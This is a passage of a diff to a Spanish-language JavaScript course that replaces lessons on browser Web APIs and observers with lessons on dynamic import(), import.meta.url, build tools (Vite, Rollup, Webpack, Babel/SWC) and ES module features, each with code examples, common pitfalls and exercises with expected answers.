+> **Trampa común:** Añadir `"exports"` a una librería y olvidar incluir el punto de entrada raíz `"."` o declarar una coma final inválida en `package.json`; en el primer caso `import "@academia/dominio"` fallará con `ERR_PACKAGE_PATH_NOT_EXPORTED` y en el segundo `npm` abortará al parsear el JSON.
+
+#### Ejercicio verificable 4
+
+Dado el `package.json` de `@academia/dominio` del ejemplo (con `"exports"` definiendo solo `"."` y `"./estados"`), ¿qué sucede si otro paquete intenta ejecutar `import { crearGuia } from "@academia/dominio/src/guia.js"`?
+
+**Respuesta esperada:** Node.js y el bundler rechazan la importación con el error `ERR_PACKAGE_PATH_NOT_EXPORTED`, porque el campo `"exports"` bloquea el acceso a cualquier archivo interno que no esté listado explícitamente en el mapa.
+
+</details>
+
+### Tema 5: import() dinámico e import.meta · Avanzado · 40 min
+
+<details open>
+<summary><strong>Capa 1 — Lectura</strong></summary>
+
+#### Objetivos
+
+Al finalizar este tema podrás:
+
+- Cargar módulos bajo demanda con `import()` dinámico y gestionar estados de carga, bloqueo de clics repetidos y recuperación ante fallos de red.
+- Resolver rutas a recursos relativos al módulo actual usando `new URL("./datos/catalogo.json", import.meta.url)` sin depender del directorio de trabajo ni de la ruta HTML.
+- Integrar una funcionalidad opcional (`abrirAuditoria`) que no penaliza el arranque de la aplicación.
+
+> **Problema real:** Un módulo intenta cargar `./datos/catalogo.json` usando una ruta relativa como cadena simple (`fetch("./datos/catalogo.json")`), lo que funciona en `/` pero devuelve 404 cuando el usuario navega a una subruta como `/entregas/RF-101`, y un error de red al hacer `import()` deja el botón deshabilitado de forma permanente.
+
+> **Modelo mental:** `import()` es una expresión que devuelve una `Promise` resuelta con el objeto de espacio de nombres del módulo cuando el chunk termina de descargarse y evaluarse; `import.meta.url` expone la URL absoluta del archivo donde vive el código actual, permitiendo que `new URL(relativa, import.meta.url)` sea estable en cualquier ruta y detectable por Vite para empaquetar el asset.
+
+#### Glosario del tema
+
+- **`import()` dinámico:** Expresión asíncrona que solicita y evalúa un módulo en tiempo de ejecución devolviendo una promesa con sus exports.
+- **`import.meta.url`:** Metadato estándar de ESM que contiene la URL absoluta del módulo actual tanto en navegadores como en Node.js.
+- **Recuperación de UI ante rechazo:** Manejo del bloque `catch` que informa al usuario y reactiva el control (`boton.disabled = false`) cuando falla la descarga del chunk.
+
+</details>
+
+<details>
+<summary><strong>Capa 2 — Construcción</strong></summary>
+
+#### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `./datos/catalogo.json` · Estado previo: continúas sobre el trabajo verificado en el **Tema 4** dentro de `~/labs/javascript/m8` · Ejecución: `mkdir ejemplo-import-dinamico`.
+
+```bash
+mkdir ejemplo-import-dinamico
+cd ejemplo-import-dinamico
+npm init -y
+mkdir src
+```
+
+```js
+export function abrirAuditoria(contenedor) {
+  // El módulo opcional recibe explícitamente el nodo donde debe renderizar.
+  contenedor.textContent = "Auditoría cargada para RF-101";
+}
+
+export const rutaCatalogo = new URL("./datos/catalogo.json", import.meta.url);
+```
+
+```js
+const boton = document.querySelector("#auditoria");
+const estado = document.querySelector("#estado-auditoria");
+
+boton.addEventListener("click", async () => {
+  boton.disabled = true;
+  estado.textContent = "Cargando auditoría…";
+
+  try {
+    // El navegador solicita este chunk únicamente al ejecutar import().
+    const { abrirAuditoria } = await import("./auditoria.js");
+    abrirAuditoria(estado);
+  } catch (error) {
+    console.error("No se pudo cargar auditoría", error);
+    estado.textContent = "Auditoría no disponible. Intenta de nuevo.";
+    boton.disabled = false;
+  }
 });
 ```
 
 ```bash
-npx --yes http-server -p 8000 -c-1
-```
-
-Abre `http://localhost:8000`. `-c-1` desactiva la caché para que cada recarga traiga tus cambios.
-
-> **Trampa común:** Insertar dinámicamente el elemento `<p role="status">` en el mismo instante en que se asigna su texto de error; muchos lectores de pantalla solo anuncian cambios en regiones vivas que ya existían en el DOM antes de actualizar su `textContent`.
-
-#### Ejercicio verificable 4
-
-En `formulario.js`, si el usuario escribe `"  ENV-42  "` con espacios al principio y al final y pulsa "Comprobar formato", ¿qué valor toma `aria-invalid` en `#codigo` y por qué?
-
-**Respuesta esperada:** Toma `"false"` (válido), porque `input.value.trim()` elimina los espacios extremos antes de evaluar `/^ENV-\d+$/`, permitiendo tolerar espacios accidentales al pegar el código sin rechazar al usuario.
-
-</details>
-
-### Tema 5: Web APIs — localStorage e IntersectionObserver · Avanzado · 40 min
-
-<details open>
-<summary><strong>Capa 1 — Lectura</strong></summary>
-
-#### Objetivos
-
-Al finalizar este tema podrás:
-
-- Persistir preferencias no sensibles en `localStorage` con serialización JSON y recuperación segura frente a datos corruptos o versiones antiguas.
-- Implementar carga paginada bajo demanda con `IntersectionObserver`, `rootMargin` y un bloqueo de reentrada (`cargando`) sin usar listeners de `scroll`.
-- Desconectar el observador (`disconnect()`) cuando ya no quedan páginas o al desmontar el componente.
-
-> **Problema real:** Una aplicación falla con pantalla en blanco al arrancar porque un despliegue anterior guardó un texto plano en `localStorage` que hace fallar `JSON.parse()`, mientras que un scroll infinito basado en el evento `scroll` dispara decenas de peticiones duplicadas por segundo al llegar al final de la lista.
-
-> **Modelo mental:** `localStorage` es un almacenamiento síncrono clave-valor de strings que debe tratarse como entrada no confiable (protegida con `try/catch` y lista blanca de valores); `IntersectionObserver` delega el cálculo de intersección al motor de composición del navegador y entrega notificaciones asíncronas solo cuando el sentinela cruza el margen configurado (`rootMargin`), evitando lecturas costosas de geometría en el hilo principal.
-
-#### Glosario del tema
-
-- **`localStorage`:** Almacenamiento persistente por origen en el navegador que guarda pares clave-valor como strings entre recargas y sesiones.
-- **`IntersectionObserver`:** Web API asíncrona que notifica cuando un elemento observado entra o sale del viewport o de un contenedor raíz con un margen opcional (`rootMargin`).
-- **Sentinela:** Elemento vacío colocado al final de una lista para detectar de forma económica cuándo el usuario se acerca al final y solicitar la siguiente página.
-
-#### LA ANALOGÍA
-**Conceptos clave:** persistencia simple del lado del cliente, observación eficiente de visibilidad.
-
-`localStorage` proporciona una forma simple de persistir datos como strings en el navegador del usuario, sobreviviendo entre recargas de página e incluso entre sesiones completas del navegador (a diferencia de `sessionStorage`, que se limpia al cerrar la pestaña), útil para casos como recordar preferencias del usuario o guardar un borrador de formulario sin necesidad de un servidor. Es importante recordar que `localStorage` solo almacena strings: guardar objetos requiere serializarlos explícitamente con `JSON.stringify()` antes de guardar, y deserializarlos con `JSON.parse()` al leer, y que su capacidad es limitada (típicamente unos pocos megabytes según el navegador), inapropiado para almacenar volúmenes grandes de datos.
-
-`IntersectionObserver` es una API moderna y eficiente para detectar cuándo un elemento entra o sale del viewport visible (o de cualquier otro elemento contenedor especificado), reemplazando el patrón anterior, mucho menos eficiente, de escuchar el evento `scroll` y calcular manualmente en cada disparo si un elemento específico está visible (una operación costosa si se ejecuta en cada uno de los muchos eventos de scroll que ocurren durante un desplazamiento continuo del usuario). En vez de eso, `IntersectionObserver` notifica de forma asíncrona y eficiente, gestionada internamente por el navegador, exactamente cuándo ocurre un cambio real de intersección, sin necesidad de recalcular constantemente en cada pequeño movimiento de scroll.
-
-El caso de uso más común de `IntersectionObserver` es el scroll infinito: colocar un elemento "sentinela" invisible al final de una lista de resultados, y observar cuándo ese sentinela se vuelve visible en el viewport (indicando que el usuario se ha desplazado hasta cerca del final de la lista actual), disparando en ese momento la carga de más resultados adicionales, típicamente mediante una petición a una API (Módulo 6). Otro uso frecuente es implementar "lazy loading" de imágenes: cargar la imagen real de un elemento solo cuando ese elemento se acerca a entrar en el viewport visible, en vez de cargar todas las imágenes de la página completa desde el inicio, mejorando el tiempo de carga inicial percibido.
-
-Ambas APIs —`localStorage` e `IntersectionObserver`— ilustran un principio recurrente en el diseño de APIs modernas del navegador: preferir mecanismos declarativos y eficientes gestionados internamente por el navegador (observadores) sobre patrones imperativos que requieren que el propio JavaScript de la aplicación recalcule constantemente el estado relevante en respuesta a eventos de alta frecuencia como el scroll.
-
-**Analogía:** `localStorage` es como una libreta personal que cada visitante deja guardada en su propia casillero al salir de un edificio, disponible de nuevo exactamente donde la dejó en su próxima visita; `IntersectionObserver` es como un sensor de movimiento inteligente que notifica automáticamente cuando algo entra en un área específica, en vez de requerir que alguien revise constantemente y de forma manual esa área cada fracción de segundo.
-
-**¿Por qué es importante?** `IntersectionObserver` es sustancialmente más eficiente que escuchar `scroll` manualmente para detectar visibilidad, y `localStorage` es la forma más simple de persistencia del lado del cliente sin requerir un backend, ambas ampliamente usadas en interfaces web reales.
-
-</details>
-
-<details>
-<summary><strong>Capa 2 — Construcción</strong></summary>
-
-#### Implementación paso a paso
-```bash
-mkdir ejemplo-web-apis
-cd ejemplo-web-apis
-npm init -y
-mkdir src
-touch index.html
-```
-
-```js
-const CLAVE = "app:filtro";
-
-export function prepararPreferencias(select) {
-  try {
-    // JSON.parse puede fallar si otra versión escribió un valor incompatible.
-    const guardado = JSON.parse(localStorage.getItem(CLAVE) ?? "null");
-    if (["TODAS", "CREADA", "EN_RUTA"].includes(guardado)) select.value = guardado;
-  } catch (error) {
-    console.warn("Preferencia dañada; se usará TODAS", error);
-    localStorage.removeItem(CLAVE);
-    select.value = "TODAS";
-  }
-
-  select.addEventListener("change", () => {
-    localStorage.setItem(CLAVE, JSON.stringify(select.value));
-  });
-}
-
-export function observarSiguientePagina(sentinela, cargarPagina) {
-  let cargando = false;
-  const observador = new IntersectionObserver(async ([entrada]) => {
-    if (!entrada.isIntersecting || cargando) return;
-    cargando = true;
-    try {
-      const hayMas = await cargarPagina();
-      if (!hayMas) observador.disconnect();
-    } finally {
-      cargando = false;
-    }
-  }, { rootMargin: "200px" });
-  observador.observe(sentinela);
-  return () => observador.disconnect();
-}
-```
-
-```bash
 npm run dev
+npm run build
 ```
 
-> **Trampa común:** Omitir la bandera de guardia (`cargando`) dentro del callback de `IntersectionObserver` o no restablecerla en `finally`: si el sentinela permanece visible mientras la petición sigue pendiente, o si `cargarPagina()` rechaza con error, se disparan cargas duplicadas o el scroll infinito queda bloqueado para siempre.
+> **Trampa común:** Deshabilitar el botón antes del `await import(...)` y olvidar rehabilitarlo dentro del `catch`; si la conexión se corta momentáneamente al descargar el chunk diferido, el usuario queda sin posibilidad de reintentar sin recargar toda la página.
 
 #### Ejercicio verificable 5
 
-En `prepararPreferencias(select)`, ¿qué ocurre si alguien edita manualmente en DevTools la clave `app:filtro` en `localStorage` y guarda el valor `"{mal-json"` antes de recargar la página?
+En `src/main.js`, ¿por qué `boton.disabled = false` está dentro del `catch` y no en un `finally`? ¿Qué ocurriría si la carga tiene éxito y el usuario vuelve a pulsar el botón?
 
-**Respuesta esperada:** `JSON.parse` lanza un `SyntaxError` capturado por el `catch`, se registra una advertencia en consola, se elimina la clave corrupta con `localStorage.removeItem(CLAVE)` y el selector se restablece de forma segura a `"TODAS"`.
+**Respuesta esperada:** Al poner `boton.disabled = false` solo en `catch`, si la carga falla el usuario puede reintentar, mientras que si tiene éxito el botón permanece deshabilitado evitando disparar `abrirAuditoria` de forma repetida e innecesaria sobre una auditoría ya cargada.
 
 </details>
 
-### Tema 6: ResizeObserver y MutationObserver · Avanzado · 40 min
+### Tema 6: Webpack, Rollup y Babel/SWC · Avanzado · 45 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -475,34 +484,33 @@ En `prepararPreferencias(select)`, ¿qué ocurre si alguien edita manualmente en
 
 Al finalizar este tema podrás:
 
-- Adaptar el layout de un componente según su ancho real usando `ResizeObserver` y variables CSS (`--columnas`) en lugar de escuchar el evento global `window.resize`.
-- Detectar inserciones de nodos externos con `MutationObserver` acotando estrictamente la observación a `{ childList: true }`.
-- Devolver una función `destruir()` que desconecte ambos observadores al retirar la vista.
+- Separar las responsabilidades de servidor de desarrollo, bundler de producción y transpilador de sintaxis entre Vite, Rollup, Webpack, Babel y SWC.
+- Documentar una decisión arquitectónica (ADR) basada en criterios observables en lugar de preferencias subjetivas.
+- Medir de forma repetible la cantidad de chunks y el peso total en bytes de `dist/assets/` mediante un script Node.js.
 
-> **Problema real:** Un panel lateral colapsable cambia el ancho del tablero de entregas sin redimensionar la ventana del navegador, dejando las columnas apretadas porque el código escuchaba `window.resize`; simultáneamente, un `MutationObserver` mal configurado con `{ subtree: true, attributes: true }` provoca bucles infinitos al reaccionar a sus propios cambios de atributos.
+> **Problema real:** Un equipo migra de bundler por moda sin medir antes ni después, duplicando la complejidad de configuración (Babel + Webpack manual) cuando el cuello de botella real era una librería pesada sin dividir en chunks.
 
-> **Modelo mental:** `ResizeObserver` observa la caja de contenido de un nodo concreto y entrega su `contentRect` en cada cambio real de tamaño, independientemente de qué lo causó; `MutationObserver` acumula en microtasks los `MutationRecord` producidos por cambios en el árbol DOM, por lo que limitar sus opciones al mínimo necesario (`childList: true`) evita trabajo superfluo y ciclos de retroalimentación.
+> **Modelo mental:** El pipeline moderno divide el trabajo en tres capas: transpilación de sintaxis (Babel, SWC o esbuild), resolución y empaquetado del grafo de módulos (Rollup o Webpack) y orquestación de desarrollo rápido (Vite); evaluar una herramienta requiere medir tiempo de build, número de chunks y bytes emitidos sobre el mismo código fuente.
 
 #### Glosario del tema
 
-- **`ResizeObserver`:** API del navegador que notifica cambios de dimensiones de elementos específicos a partir de `entry.contentRect`.
-- **`MutationObserver`:** API asíncrona que observa cambios estructurales (hijos, atributos o texto) en un nodo del DOM.
-- **Desconexión (`disconnect()`):** Método que detiene todas las observaciones activas y libera las referencias retenidas por el observer.
+- **ADR (Architecture Decision Record):** Documento breve que registra el contexto, las alternativas evaluadas, la decisión tomada y sus consecuencias medibles.
+- **Bundler:** Herramienta (como Rollup o Webpack) que recorre el grafo de dependencias y genera los artefactos optimizados para producción.
+- **Transpilador:** Compilador fuente a fuente (como Babel, SWC o esbuild) que traduce sintaxis moderna o TypeScript a JavaScript compatible con los entornos objetivo.
 
-#### LA ANALOGÍA
-**Conceptos clave:** observación de cambios de tamaño y de cambios en el árbol del DOM.
+#### CÓMO FUNCIONA
+```mermaid
+flowchart TD
+    NEED{"Necesidad principal"}
+    NEED -->|"aplicación nueva"| VITE["Vite: desarrollo + build"]
+    NEED -->|"biblioteca"| ROLLUP["Rollup"]
+    NEED -->|"proyecto legado configurable"| WEBPACK["Webpack"]
+    NEED -->|"transformar sintaxis"| TRANSFORM["Babel / SWC / esbuild"]
+```
 
-`ResizeObserver` notifica de forma eficiente cuándo el tamaño de un elemento observado cambia, ya sea por una acción directa del usuario (redimensionar la ventana del navegador) o indirectamente por cambios de layout provocados por otro contenido de la página (como una imagen que termina de cargar y empuja el tamaño de un contenedor adyacente). Antes de esta API, detectar cambios de tamaño de un elemento específico (no de toda la ventana) requería trucos indirectos y menos confiables, como escuchar el evento `resize` global de la ventana y recalcular manualmente el tamaño de cada elemento de interés, un enfoque que además no capturaba cambios de tamaño provocados por causas distintas al redimensionamiento de la ventana completa.
-
-`MutationObserver` notifica cuándo el árbol del DOM cambia dentro de un elemento observado: adición o eliminación de nodos hijos, cambios de atributos, o cambios de texto, según qué tipos de mutación se configuren explícitamente al crear el observador. Este mecanismo es útil para reaccionar a cambios en el DOM provocados por código externo sobre el que no se tiene control directo (por ejemplo, una biblioteca de terceros que inserta contenido dinámicamente en un contenedor específico), permitiendo ejecutar lógica propia en respuesta a esos cambios sin necesidad de modificar el código de esa biblioteca externa directamente.
-
-Ambos observadores comparten un patrón de diseño común con `IntersectionObserver` (Tema 4): en vez de sondear activamente el estado (verificar repetidamente y de forma manual si algo cambió, un patrón costoso e ineficiente conocido como "polling"), se registra un callback una única vez, y el navegador se encarga internamente de notificar de forma eficiente y asíncrona exactamente cuándo ocurre el cambio relevante, sin desperdiciar ciclos de procesamiento en verificaciones innecesarias cuando nada ha cambiado realmente.
-
-Es importante desconectar estos observadores explícitamente (`observer.disconnect()`) cuando el elemento que observan se elimina de la página o cuando la lógica que depende de ellos ya no es necesaria, para evitar que el observador siga consumiendo recursos innecesariamente de forma indefinida, un descuido de limpieza que, aunque no cause errores visibles inmediatos, puede acumular overhead innecesario en aplicaciones de larga duración con muchos componentes creándose y destruyéndose dinámicamente.
-
-**Analogía:** `ResizeObserver` es como un sastre que automáticamente te notifica en cuanto detecta que tu talla cambió, sin que tengas que medirte constantemente tú mismo; `MutationObserver` es como una cámara de seguridad que notifica automáticamente cualquier cambio específico en una habitación vigilada (algo que entra, sale, o se mueve), sin necesidad de revisar manualmente la habitación cada cierto tiempo para comprobar si algo cambió.
-
-**¿Por qué es importante?** Estos observadores permiten reaccionar eficientemente a cambios de tamaño o de estructura del DOM sin recurrir a sondeo costoso e ineficiente, un patrón de diseño consistente y recomendado en las Web APIs modernas del navegador.
+1. **Orquestación moderna para aplicaciones (`Vite`):** Si inicias una aplicación web nueva, Vite combina servidor de desarrollo rápido sobre ESM nativo con builds de producción listos sin configuración manual extensa.
+2. **Empaquetado especializado (`Rollup` vs `Webpack`):** Para publicar una biblioteca limpia con múltiples formatos y *tree-shaking* preciso destaca `Rollup`, mientras `Webpack` sigue siendo la opción cuando mantienes un proyecto legado con plugins y loaders muy personalizados.
+3. **Capa de transformación de sintaxis:** Herramientas como `Babel`, `SWC` y `esbuild` se encargan específicamente de transpilar TypeScript, JSX o sintaxis moderna a JavaScript compatible con tu objetivo.
 
 </details>
 
@@ -510,54 +518,64 @@ Es importante desconectar estos observadores explícitamente (`observer.disconne
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `scripts/medir-build.js` · Estado previo: continúas sobre el trabajo verificado en el **Tema 5** dentro de `~/labs/javascript/m8` · Ejecución: `mkdir ejemplo-build-tools`.
+
+
 ```bash
-mkdir ejemplo-observers
-cd ejemplo-observers
+mkdir ejemplo-build-tools
+cd ejemplo-build-tools
 npm init -y
 mkdir src
-touch index.html
+```
+
+```md
+# ADR-001: herramienta de build del proyecto
+
+## Contexto
+La aplicación usa ESM, carga diferida y necesita desarrollo rápido.
+
+## Alternativas
+- Vite: servidor de desarrollo y build de aplicación.
+- Webpack: ecosistema maduro y configuración granular.
+- Rollup directo: control fino para bibliotecas.
+
+## Decisión
+Mantener Vite mientras soporte navegadores, plugins y despliegue requeridos.
+
+## Consecuencias
+Aceptamos su convención y mediremos build, chunks y compatibilidad en CI.
 ```
 
 ```js
-export function observarPanel(panel, lista) {
-  const tamanos = new ResizeObserver(([entrada]) => {
-    // El ancho del componente decide su layout, no el ancho de la ventana.
-    const columnas = entrada.contentRect.width >= 720 ? 3 : 1;
-    lista.style.setProperty("--columnas", columnas);
-    console.log("COLUMNAS", columnas);
-  });
+import { readdir, stat } from "node:fs/promises";
 
-  const mutaciones = new MutationObserver((registros) => {
-    const agregados = registros.reduce((total, registro) => total + registro.addedNodes.length, 0);
-    console.log("NODOS EXTERNOS", agregados);
-  });
+const carpeta = new URL("../dist/assets/", import.meta.url);
+const archivos = await readdir(carpeta);
+const tamanos = await Promise.all(
+  archivos.map(async (archivo) => (await stat(new URL(archivo, carpeta))).size),
+);
 
-  tamanos.observe(panel);
-  // Observamos solo hijos directos; no atributos ni todo el subárbol.
-  mutaciones.observe(lista, { childList: true });
-
-  return function destruir() {
-    tamanos.disconnect();
-    mutaciones.disconnect();
-  };
-}
+// Una medición repetible es evidencia; una impresión subjetiva no lo es.
+console.log({ chunks: archivos.length, bytes: tamanos.reduce((a, b) => a + b, 0) });
 ```
 
 ```bash
-npm run dev
+npm run build
+node scripts/medir-build.js
 ```
 
-> **Trampa común:** Activar `{ subtree: true, attributes: true, childList: true }` por defecto en `MutationObserver` cuando solo necesitas detectar hijos directos: cada cambio de clase o estilo en cualquier descendiente dispara el callback, degradando la fluidez de la página.
+> **Trampa común:** Confundir el rol de un transpilador (Babel/SWC) con el de un bundler (Rollup/Webpack): transpilar archivos de forma aislada no resuelve *tree-shaking* ni *code-splitting* entre módulos, y medir el rendimiento solo por percepción visual oculta regresiones de peso en `dist/assets/`.
 
 #### Ejercicio verificable 6
 
-En `observarPanel(panel, lista)`, si otro script cambia un atributo `class` de un `<li>` existente dentro de `lista` sin añadir ni quitar nodos, ¿se ejecutará el callback de `mutaciones`? ¿Por qué?
+En `scripts/medir-build.js`, ¿por qué se utiliza `Promise.all(archivos.map(...))` junto con `new URL("../dist/assets/", import.meta.url)` en lugar de leer los tamaños secuencialmente con una ruta relativa como `"./dist/assets"`?
 
-**Respuesta esperada:** No se ejecutará, porque `mutaciones.observe(lista, { childList: true })` únicamente observa adiciones y eliminaciones de hijos directos de `lista`, ignorando cambios de atributos y mutaciones en descendientes más profundos.
+**Respuesta esperada:** `new URL(..., import.meta.url)` garantiza que la ruta a `dist/assets/` funcione sin importar desde qué directorio se invoque `node`, y `Promise.all` consulta los metadatos (`stat`) de todos los chunks en paralelo para obtener la suma total de bytes más rápido.
 
 </details>
 
-### Tema 7: requestAnimationFrame y requestIdleCallback · Avanzado · 40 min
+### Tema 7: Módulos ES a fondo: top-level await, ciclos de importación e import maps · Avanzado · 45 min
 
 <details open>
 <summary><strong>Capa 1 — Lectura</strong></summary>
@@ -566,34 +584,33 @@ En `observarPanel(panel, lista)`, si otro script cambia un atributo `class` de u
 
 Al finalizar este tema podrás:
 
-- Animar transformaciones en JavaScript sincronizadas con el repintado mediante `requestAnimationFrame` y cálculo de progreso basado en `timestamp`.
-- Respetar la preferencia del sistema `prefers-reduced-motion: reduce` y devolver una función de cancelación con `cancelAnimationFrame`.
-- Planificar tareas no urgentes con `requestIdleCallback` incorporando un fallback seguro para navegadores que no lo implementan (como Safari).
+- Utilizar *top-level `await`* en un módulo `.mjs` para cargar configuración asíncrona antes de que los módulos consumidores continúen su evaluación.
+- Explicar cómo funcionan los *live bindings* de ESM en dependencias circulares (`a.mjs` ↔ `b.mjs`) y por qué leer un import dentro de una función evita errores de inicialización.
+- Ejecutar módulos ES nativos en Node.js usando la extensión `.mjs` sin modificar `package.json`.
 
-> **Problema real:** Una barra de progreso animada incrementando `x += 4` en cada frame corre al doble de velocidad en monitores de 120 Hz que en pantallas de 60 Hz, ignora a usuarios sensibles al movimiento y falla con `TypeError` en Safari al invocar `requestIdleCallback` sin comprobar soporte.
+> **Problema real:** Dos módulos que se importan mutuamente fallan en producción con `ReferenceError: Cannot access 'nombreA' before initialization` porque uno lee el valor importado en el nivel superior antes de que el otro haya terminado de evaluar sus `const`.
 
-> **Modelo mental:** El navegador ejecuta `requestAnimationFrame` justo antes de la fase de estilo, layout y pintado de cada frame entregando un `DOMHighResTimeStamp` monótono: derivar el progreso de `(timestamp - inicio) / duracionMs` desacopla la duración real de la tasa de refresco; por su parte, `requestIdleCallback` aprovecha el tiempo sobrante al final del frame para tareas diferibles sin competir con la interacción del usuario.
+> **Modelo mental:** En ESM las importaciones no son copias sino enlaces vivos (*live bindings*) a la memoria del módulo exportador; si un módulo usa *top-level `await`*, V8 pausa la evaluación de todos sus dependientes hasta que la promesa se resuelva, y en un ciclo de importación las declaraciones `function` se elevan durante la instanciación mientras que las `const` permanecen en la Zona Muerta Temporal (TDZ) hasta que se evalúa su línea.
 
 #### Glosario del tema
 
-- **`requestAnimationFrame` (rAF):** API que agenda un callback justo antes del próximo repintado del navegador, recibiendo un `timestamp` de alta precisión.
-- **`requestIdleCallback`:** API que programa trabajo de baja prioridad en ventanas ociosas del hilo principal, con opción de `timeout` máximo.
-- **`prefers-reduced-motion`:** Media query del sistema operativo que indica que el usuario prefiere reducir o eliminar animaciones continuas.
+- **Top-level `await`:** Capacidad de usar `await` directamente en el cuerpo principal de un módulo ES, convirtiendo su evaluación en asíncrona para todo módulo que lo importe.
+- **Live binding (enlace vivo):** Vínculo directo de solo lectura entre un `import` y la variable exportada, cuyo valor refleja el estado actual tras la evaluación.
+- **Ciclo de importación:** Relación en la que el módulo A importa a B y B importa a A; es seguro solo si los valores `const`/`let` se leen después de la evaluación (por ejemplo, dentro de funciones).
 
-#### LA ANALOGÍA
-**Conceptos clave:** sincronización con el ciclo de renderizado, trabajo de baja prioridad en tiempo ocioso.
+#### CÓMO FUNCIONA
+```mermaid
+flowchart LR
+    M["main.mjs"] --> C["config.mjs<br/>top-level await"]
+    M --> A["a.mjs"]
+    A --> B["b.mjs"]
+    B -. "ciclo: lee a.mjs solo dentro de funciones" .-> A
+    C --> J["config.json"]
+```
 
-`requestAnimationFrame(callback)` programa la ejecución de `callback` justo antes de que el navegador realice el siguiente repintado visual de la página, típicamente sincronizado con la frecuencia de actualización de la pantalla del usuario (comúnmente 60 veces por segundo). Esto lo hace la herramienta correcta para cualquier animación programada directamente en JavaScript (en vez de usar animaciones CSS, que suelen ser preferibles cuando son suficientes para el efecto deseado): usar `setTimeout` con un intervalo fijo para animaciones produce resultados visualmente inconsistentes, porque no está sincronizado con el ciclo real de repintado del navegador y puede disparar la actualización en momentos que no coinciden con cuándo el navegador realmente va a repintar la pantalla, mientras que `requestAnimationFrame` garantiza que cada actualización de la animación ocurra exactamente en sincronía con un repintado real, evitando tanto actualizaciones desperdiciadas (que ocurren pero nunca se muestran porque el navegador aún no repintó) como saltos visuales perceptibles.
-
-`requestIdleCallback(callback)` programa la ejecución de `callback` durante un período de tiempo en que el navegador está genuinamente ocioso (sin trabajo urgente pendiente de renderizado o de respuesta a interacción del usuario), siendo apropiado para trabajo de baja prioridad que puede posponerse sin afectar la experiencia percibida por el usuario, como el registro de analíticas no urgentes, pre-cálculos especulativos que podrían no llegar a necesitarse, o limpieza de datos en segundo plano. El callback recibe un objeto con información sobre cuánto tiempo restante de ociosidad está disponible, permitiendo que el propio código decida ceder el control de vuelta al navegador antes de que ese tiempo se agote, en vez de monopolizar el hilo principal con trabajo prolongado que podría retrasar una interacción urgente del usuario que llegue en medio de esa ejecución.
-
-Elegir entre estos dos mecanismos según la naturaleza del trabajo —visualmente crítico y sincronizado con el repintado (`requestAnimationFrame`) frente a genuinamente prescindible y de baja prioridad (`requestIdleCallback`)— es importante para no congestionar innecesariamente el hilo principal de JavaScript con trabajo que compite por los mismos recursos que la interactividad y la fluidez visual que el usuario percibe directamente, una consideración de rendimiento particularmente relevante en aplicaciones con animaciones complejas o con volúmenes grandes de procesamiento de datos en segundo plano.
-
-Ambas APIs, junto con los observadores del Tema 6, forman parte de un conjunto más amplio de herramientas del navegador diseñadas específicamente para que el código de la aplicación pueda cooperar de forma eficiente con el ciclo de renderizado y con la disponibilidad real de recursos del navegador, en vez de competir ciegamente por el hilo único de JavaScript sin ninguna consideración de prioridad o de sincronización con el repintado visual real.
-
-**Analogía:** `requestAnimationFrame` es como sincronizar cada paso de un bailarín exactamente con el compás de la música (el ciclo de repintado del navegador), garantizando que cada movimiento se vea fluido y en el momento correcto; `requestIdleCallback` es como aprovechar los momentos de pausa genuina entre tareas urgentes de un equipo de trabajo para adelantar tareas de baja prioridad que pueden esperar, sin interrumpir nunca el trabajo urgente cuando este llega.
-
-**¿Por qué es importante?** Usar la API correcta según la naturaleza del trabajo —animaciones sincronizadas frente a trabajo de baja prioridad diferible— evita competir innecesariamente por recursos del hilo principal con la interactividad y fluidez visual que el usuario percibe directamente.
+1. **Bloqueo ordenado con *top-level `await`*:** Cuando `main.mjs` importa `config.mjs` y este usa `await readFile(...)` en el nivel superior, V8 pausa la evaluación de `main.mjs` hasta que `config.json` se haya leído y parseado.
+2. **Enlaces vivos en ciclos (`a.mjs` ↔ `b.mjs`):** En ESM las importaciones son *live bindings*; si `b.mjs` lee un `export const` de `a.mjs` en el nivel superior antes de que `a.mjs` termine su inicialización, falla en la TDZ.
+3. **Resolución segura de ciclos:** Diferir la lectura de los símbolos importados dentro de funciones en `b.mjs` garantiza que, al invocarse, ambos módulos ya finalizaron su inicialización y los enlaces vivos contienen sus valores reales.
 
 </details>
 
@@ -601,59 +618,175 @@ Ambas APIs, junto con los observadores del Tema 6, forman parte de un conjunto m
 <summary><strong>Capa 2 — Construcción</strong></summary>
 
 #### Implementación paso a paso
-```bash
-mkdir ejemplo-animacion
-cd ejemplo-animacion
-npm init -y
-mkdir src
-touch index.html
+
+> **Origen del ejemplo:** Proyecto **Seguimiento público accesible** · Carpeta `~/labs/javascript/m8` · Archivo/entorno `a.mjs` · Estado previo: continúas sobre el trabajo verificado en el **Tema 6** dentro de `~/labs/javascript/m8` · Ejecución: `valida el archivo con jq . o en la herramienta del módulo`.
+
+
+```json
+{ "region": "bogota" }
 ```
 
 ```js
-export function animarMarcador(elemento, destinoPx, duracionMs = 800) {
-  if (matchMedia("(prefers-reduced-motion: reduce)").matches) {
-    elemento.style.transform = `translateX(${destinoPx}px)`;
-    return () => {};
-  }
+import { readFile } from 'node:fs/promises';
 
-  let id;
-  let inicio;
-  function frame(timestamp) {
-    inicio ??= timestamp;
-    // El progreso depende del tiempo; una pantalla lenta no cambia la duración.
-    const progreso = Math.min((timestamp - inicio) / duracionMs, 1);
-    elemento.style.transform = `translateX(${destinoPx * progreso}px)`;
-    if (progreso < 1) id = requestAnimationFrame(frame);
-  }
-  id = requestAnimationFrame(frame);
-  return () => cancelAnimationFrame(id);
+// Top-level await: quien importe este módulo espera a que el archivo se lea.
+const texto = await readFile(new URL('./config.json', import.meta.url), 'utf8');
+export const config = JSON.parse(texto);
+```
+
+```js
+import { nombreB } from './b.mjs';
+
+export const nombreA = 'A';
+export function saludar() {
+  return `A conoce a ${nombreB()}`;
+}
+```
+
+```js
+import { nombreA } from './a.mjs';
+
+export function nombreB() {
+  return 'B';
 }
 
-export function cuandoHayaTiempo(tarea) {
-  // Safari puede no ofrecer requestIdleCallback; el fallback conserva funcionalidad.
-  if ("requestIdleCallback" in window) return requestIdleCallback(tarea, { timeout: 2000 });
